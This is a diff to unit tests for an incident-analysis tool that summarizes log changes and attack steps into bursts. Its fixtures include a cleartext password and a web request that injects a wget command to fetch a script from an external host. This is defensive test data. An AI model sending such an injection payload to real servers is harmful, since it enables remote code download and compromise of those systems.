@@ -632,6 +632,21 @@ class NoLinkTest(unittest.TestCase):
         self.assertIn(("Credential access (step 1 on web-01)",), [(k,) for k, _ in acts])
         self.assertIn(("Execution (step 2 on app-01)",), [(k,) for k, _ in acts])
 
+    def test_changes_of_several_kinds_are_counted_by_kind(self):
+        from voyager.analyzers import incident
+        H = 3600
+
+        def ctx(src, rule, title, h):
+            return {"id": src + rule, "rule": rule, "title": title, "source": src, "t0": h * H, "t1": 599 * H,
+                    "count": 7, "sev": "medium", "criterion": "", "detail": ""}
+        res = {"period": [0, 600 * H - 1], "hits": [],
+               "findings": [ctx("vault", "timeline.new", "New source", 245),
+                            ctx("syslog", "timeline.back", "Back after a silence", 246),
+                            ctx("audit", "timeline.busy", "Busy window", 400)]}
+        line = dict(incident.summary(res, incident.build(res, set())))["Changes in the period"]
+        self.assertIn("3 changes in 2 bursts (1 source appeared, 1 came back after a silence, 1 had a busy window)",
+                      line)
+
     def test_changes_are_told_as_bursts_holding_the_steps(self):
         # owner, shapes #1, 2026-12-10: the activity centres on when new logs appeared and a window that stayed very
         # active; "16 sources started or spiked; they are not attack patterns" hid that steps 1-8 came from them
@@ -649,7 +664,7 @@ class NoLinkTest(unittest.TestCase):
                "hits": [{"t": 245 * H + 960, "host": "vault-01", "raw": "password=Winter2026x"},
                         {"t": 369 * H, "host": "web-01", "raw": f"GET /x.cgi?q=a;wget%20http://{EXT}/x.sh HTTP/1.1"}],
                "findings": [new("vault", 245), new("syslog", 263), new("nginx", 263), new("waf", 263),
-                            new("audit", 360), new("logs", 369, active=161), new("late", 532),
+                            new("audit", 360), new("logs", 369, active=161), new("late", 532, active=68),
                             step(0, "leak.secret", "Credential in clear", "vault", 245),
                             step(1, "web.cmd", "Command injection", "logs", 369)]}
         line = dict(incident.summary(res, incident.build(res, set())))["Changes in the period"]
@@ -658,6 +673,7 @@ class NoLinkTest(unittest.TestCase):
         self.assertIn(f"{incident.when(263 * H)} (C2, C3, C4)", line)
         self.assertIn(f"{incident.when(360 * H)} to {incident.when(369 * H)} (C5, C6, where step 2 was seen)", line)
         self.assertIn("busy from then on: C6 (events in 161 of the 231 hours after it appeared)", line)
+        self.assertIn("C7 (events every hour since it appeared)", line)
         self.assertNotIn("not attack patterns", line)
         crit = dict(incident.scope(res, incident.build(res, set())))["Criterion: Changes in the period"]
         self.assertIn("less than 12 hours apart", crit)
